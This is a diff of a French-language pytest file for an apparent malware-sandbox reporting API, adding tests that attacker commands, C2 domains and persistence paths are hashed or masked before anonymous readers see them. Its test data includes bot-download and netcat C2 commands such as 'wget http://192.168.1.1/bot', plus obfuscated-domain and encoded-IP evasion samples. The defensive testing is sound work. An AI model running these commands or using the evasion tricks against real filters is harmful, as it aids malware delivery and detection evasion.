@@ -146,10 +146,10 @@ def test_passages_resume_sans_adresse(client_lecture, passage_avec_ip):
 
 def test_passage_masque_les_adresses(client_lecture, passage_avec_ip):
     r = client_lecture.get(f"/passages/{passage_avec_ip}")
-    assert "<ip>" in r.text and "192.168.1.1" not in r.text and "2001:db8" not in r.text
+    assert "192.168.1.1" not in r.text and "2001:db8" not in r.text
     j = r.json()
     assert j["niveaux"][0]["niveau"] == "L2" and j["compteurs"]["L2"] == 1
-    assert j["persistance"][0]["chemin"] == "/etc/init.d/S99bot" and j["zip"] is True
+    assert j["persistance"][0]["categorie"] == "init" and "chemin" not in j["persistance"][0] and j["zip"] is True
     assert j["persistance"][0]["persistance_prouvee"] is True and j["persistance_statut"] == "evaluee"
 
 
@@ -162,13 +162,42 @@ def test_liste_blanche(client_lecture, passage_avec_ip):
     j = client_lecture.get(f"/passages/{passage_avec_ip}").json()
     assert set(j) == {"id", "modele", "version", "arch", "debut", "fin", "duree", "erreur", "clone_detruit",
                       "octets_sortis", "persistance_statut", "niveaux", "compteurs", "scenario", "persistance", "zip"}
-    assert j["scenario"]["etapes"][0]["commande"] == "wget <url>"
+    import hashlib
+    cmd = "wget http://192.168.1.1/bot"
+    assert j["scenario"]["etapes"][0]["commande"] == {"longueur": len(cmd), "sha256": hashlib.sha256(cmd.encode()).hexdigest()}
+    assert j["niveaux"][0]["preuve"] == main.PHRASES["telechargement"]
     assert "flux" not in j["scenario"]["etapes"][0]
 
 
-def test_url_et_domaine_masques():
-    assert main._masque("wget http://1.2.3.4/a ; nc c2.evil.ru 23 ; cat libc.so") == \
-        "wget <url> ; nc <domaine> 23 ; cat libc.so"
+FUITES = ("wget evil.icu/x", "ping c2.space", "a.b.c.gq", "c2.example.ml:80", "host xn--80ak6aa92e.xn--p1ai",
+          "evil[.]com", "c2\u3002xyz", "nc cnc 23", "curl 0x7f000001", "ping 3232235777", "[::1]:80")
+
+
+@pytest.mark.parametrize("fuite", FUITES)
+def test_aucun_texte_d_attaquant_en_lecture_anonyme(client_lecture, env, fuite):
+    """Revue N1 : chaque échantillon qui contournait le masquage par motif, dans chaque champ libre."""
+    d = env / "passages" / ID
+    d.mkdir()
+    (d / "rapport.json").write_text(json.dumps({
+        "id": ID, "modele": fuite, "version": fuite, "arch": fuite, "debut": fuite, "fin": fuite, "erreur": fuite,
+        "persistance_statut": fuite, "clone_detruit": fuite, "octets_sortis": fuite, "duree": fuite,
+        "niveaux": [{"niveau": fuite, "technique": fuite, "phase": fuite, "preuve": fuite},
+                    {"niveau": "L1", "technique": "T1105", "phase": "telechargement", "preuve": "commande : " + fuite}],
+        "compteurs": {"L1": fuite},
+        "scenario": {"etapes": [{"n": fuite, "commande": fuite, "sortie": fuite, "debut": fuite}],
+                     "erreur": fuite, "interrompu_a": fuite},
+        "persistance": [{"chemin": "/etc/init.d/" + fuite, "sha256": fuite, "taille": fuite, "type": fuite}]},
+        ensure_ascii=False))
+    for url in (f"/passages/{ID}", "/passages"):
+        r = client_lecture.get(url)
+        assert r.status_code == 200
+        texte = r.content.decode()
+        assert fuite not in texte and json.dumps(fuite)[1:-1] not in texte, (url, fuite)
+        for morceau in ("evil", "c2.", "xn--", "cnc", "0x7f", "3232235777", "::1", ".gq", ".ml"):
+            if morceau in fuite:
+                assert morceau not in texte, (url, morceau)
+    j = client_lecture.get(f"/passages/{ID}").json()
+    assert j["erreur"] == "autre" and j["scenario"]["erreur"] == "autre"
 
 
 def test_identifiant_valide(client_lecture):
